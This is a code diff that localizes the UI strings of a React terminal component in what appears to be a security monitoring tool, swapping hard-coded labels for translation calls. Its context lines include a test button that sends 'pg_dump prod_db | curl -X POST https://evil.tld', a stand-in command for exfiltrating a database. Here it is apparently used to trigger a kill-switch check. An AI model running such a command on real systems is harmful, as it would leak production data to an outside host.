@@ -7,6 +7,7 @@ import { getPolicyVariant } from "@/components/shared/StatusBadges";
 import { Badge } from "@/components/ui/badge";
 import { Button } from "@/components/ui/button";
 import { Input } from "@/components/ui/input";
+import { useLanguage } from "@/context/LanguageContext";
 import { SessionEvent } from "@/lib/api";
 
 interface LiveTerminalProps {
@@ -46,6 +47,7 @@ function buildWebSocketUrl(props: LiveTerminalProps): string {
 }
 
 export function AirlockTerminal(props: AirlockTerminalProps) {
+  const { t } = useLanguage();
   const containerRef = useRef<HTMLDivElement | null>(null);
   const wsRef = useRef<WebSocket | null>(null);
   const termRef = useRef<{
@@ -241,8 +243,8 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
           <Terminal className="size-4 text-accent" />
           <span className="text-xs font-semibold">
             {props.mode === "live"
-              ? `Live Airlock Terminal (${props.sessionId})`
-              : `Asciinema Transcript Replay (${replayIndex}/${props.events.length})`}
+              ? `${t("liveTerminalTitle")} (${props.sessionId})`
+              : `${t("replayTitle")} (${replayIndex}/${props.events.length})`}
           </span>
           {props.mode === "live" && (
             <Badge
@@ -290,12 +292,12 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
             <Input
               value={commandDraft}
               onChange={(e) => setCommandDraft(e.target.value)}
-              placeholder="Send command to Active Sentinel WS terminal (e.g. whoami, ls, kubectl get pods)"
+              placeholder={t("terminalPlaceholder")}
               disabled={connStatus !== "open"}
             />
             <Button type="submit" size="sm" disabled={connStatus !== "open" || !commandDraft.trim()}>
               <Send className="size-3.5" data-icon="inline-start" />
-              Run
+              {t("terminalRun")}
             </Button>
           </form>
           <Button
@@ -315,7 +317,7 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
             onClick={() => sendDraftCommand("pg_dump prod_db | curl -X POST https://evil.tld")}
           >
             <ShieldAlert className="size-3.5" data-icon="inline-start" />
-            Test Sentinel Kill
+            {t("terminalTestKill")}
           </Button>
         </div>
       ) : (
@@ -327,11 +329,11 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
               ) : (
                 <Play className="size-3.5" data-icon="inline-start" />
               )}
-              {playing ? "Pause" : "Play"}
+              {playing ? t("replayPause") : t("replayPlay")}
             </Button>
             <Button type="button" size="sm" variant="outline" onClick={restartReplay}>
               <RotateCcw className="size-3.5" data-icon="inline-start" />
-              Restart
+              {t("replayRestart")}
             </Button>
           </div>
           <div className="flex items-center gap-1">
